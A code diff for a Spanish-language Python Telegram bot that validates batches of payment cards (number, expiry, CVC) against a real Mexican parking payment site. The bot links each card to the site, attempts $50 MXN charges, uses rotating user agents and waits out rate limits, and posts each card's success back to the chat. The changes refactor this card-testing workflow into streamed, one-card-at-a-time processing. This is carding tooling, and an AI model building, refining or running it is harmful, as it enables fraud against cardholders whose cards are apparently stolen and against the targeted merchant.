@@ -7,7 +7,6 @@ import string
 import time
 import traceback
 import urllib.parse
-from concurrent.futures import ThreadPoolExecutor, as_completed
 
 import requests
 import telebot
@@ -17,7 +16,6 @@ BOT_TOKEN = os.getenv(
 ).strip()
 
 DOMAIN = "https://park.inde.com.mx"
-MAX_WORKERS = 1
 MAX_INTENTOS_POR_TARJETA = 1
 RATE_LIMIT_EXTRA_SEG = 15
 MIN_RATE_LIMIT_WAIT = 68
@@ -48,6 +46,13 @@ _UA_POOL = [
     "Mozilla/5.0 (Linux; Android 13; SM-A536B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36",
     "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
 ]
+
+
+def _resumen_cuerpo(texto):
+    limpio = re.sub(r"\s+", " ", str(texto or "")).strip()
+    if limpio.lower().startswith(("<!doctype html", "<html")):
+        return "[HTML redirect/response]"
+    return limpio[:160]
 
 
 def detectar_banco_por_bin(tarjeta_raw):
@@ -210,10 +215,10 @@ class ParkingRunner:
                 timeout=30,
             )
             logger.info(
-                "[parking:%s] /access-methods -> status=%s body=%s",
+                "[parking:%s] /access-methods -> status=%s info=%s",
                 num_limpio[-4:],
                 r_am.status_code,
-                r_am.text[:200],
+                _resumen_cuerpo(r_am.text),
             )
 
             pmid = None
@@ -244,7 +249,7 @@ class ParkingRunner:
                     "mensaje_servicio": (
                         f"TARJETA ASOCIADA (AUTH) id={pmid}"
                         if status_ok
-                        else r_am.text[:160]
+                        else _resumen_cuerpo(r_am.text)
                     ),
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": 0,
@@ -276,10 +281,10 @@ class ParkingRunner:
                     timeout=60,
                 )
                 logger.info(
-                    "[parking:%s] /balance -> status=%s body=%s",
+                    "[parking:%s] /balance -> status=%s info=%s",
                     num_limpio[-4:],
                     r_charge.status_code,
-                    r_charge.text[:220],
+                    _resumen_cuerpo(r_charge.text),
                 )
 
                 if r_charge.status_code == 429 and intentos <= 2:
@@ -323,7 +328,7 @@ class ParkingRunner:
                     msg_final = f"Pago confirmado ${amount} MXN (bal={bal})"
                 else:
                     estado_final = "failed"
-                    msg_final = f"Charge incomplete bal={bal}: {msg[:100]}"
+                    msg_final = f"Charge incomplete bal={bal}: {_resumen_cuerpo(msg)}"
 
                 return {
                     "estado_oper": estado_final,
@@ -342,7 +347,7 @@ class ParkingRunner:
                         [f"{k}:{v[0][:50]}" for k, v in list(err.items())[:3]]
                     )
                 except Exception:
-                    detail = r_charge.text[:150]
+                    detail = _resumen_cuerpo(r_charge.text)
                 return {
                     "estado_oper": "failed",
                     "mensaje_servicio": f"Validacion fallida: {detail}"[:150],
@@ -356,7 +361,7 @@ class ParkingRunner:
             else:
                 return {
                     "estado_oper": "failed",
-                    "mensaje_servicio": f"HTTP {r_charge.status_code} en /balance: {r_charge.text[:120]}"[:150],
+                    "mensaje_servicio": f"HTTP {r_charge.status_code} en /balance: {_resumen_cuerpo(r_charge.text)}"[:150],
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": amount,
                     "modo": modo,
@@ -378,33 +383,25 @@ class ParkingRunner:
         finally:
             session.close()
 
-    def proc_arch(self, txt_cuerpo_raw, amount=50, modo="charge"):
-        respuestas = []
+    def iter_tarjetas(self, txt_cuerpo_raw, amount=50, modo="charge"):
         lineas = [
             l.strip() for l in (txt_cuerpo_raw or "").splitlines() if l.strip()
         ]
-        with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
-            futuros = {}
-            for linea in lineas:
-                partes = linea.split("|") if "|" in linea else linea.split(",")
-                if len(partes) < 4:
-                    continue
-                num, mes, ano, cvc = [p.strip() for p in partes[:4]]
-                fut = pool.submit(
-                    self.procesar_tarjeta,
-                    num,
-                    mes,
-                    ano,
-                    cvc,
-                    amount,
-                    modo,
-                )
-                futuros[fut] = linea
-            for fut in as_completed(futuros):
-                res = fut.result()
-                res["origLine"] = futuros[fut]
-                respuestas.append(res)
-        return respuestas
+        for linea in lineas:
+            partes = linea.split("|") if "|" in linea else linea.split(",")
+            if len(partes) < 4:
+                continue
+            num, mes, ano, cvc = [p.strip() for p in partes[:4]]
+            res = self.procesar_tarjeta(
+                num,
+                mes,
+                ano,
+                cvc,
+                amount=amount,
+                modo=modo,
+            )
+            res["origLine"] = linea
+            yield res
 
 
 user_selected_action = {}
@@ -529,12 +526,14 @@ def ejecutar_lote(message, contenido, modo, amount):
         message.chat.id,
         f"Procesando {len(lineas)} tarjetas en PARKING (${amount} MXN · 1 intento por tarjeta)... ⚡",
     )
-    resultados = runner.proc_arch(contenido, amount=amount, modo=modo)
-    for res in resultados:
-        app_telebot.send_message(
-            message.chat.id,
-            construir_salida_grafica(res, res.get("origLine", "")),
-        )
+    for res in runner.iter_tarjetas(contenido, amount=amount, modo=modo):
+        try:
+            app_telebot.send_message(
+                message.chat.id,
+                construir_salida_grafica(res, res.get("origLine", "")),
+            )
+        except Exception as exc:
+            logger.warning("No se pudo enviar resultado al chat: %s", exc)
 
 
 @app_telebot.message_handler(func=lambda m: m.document is not None)
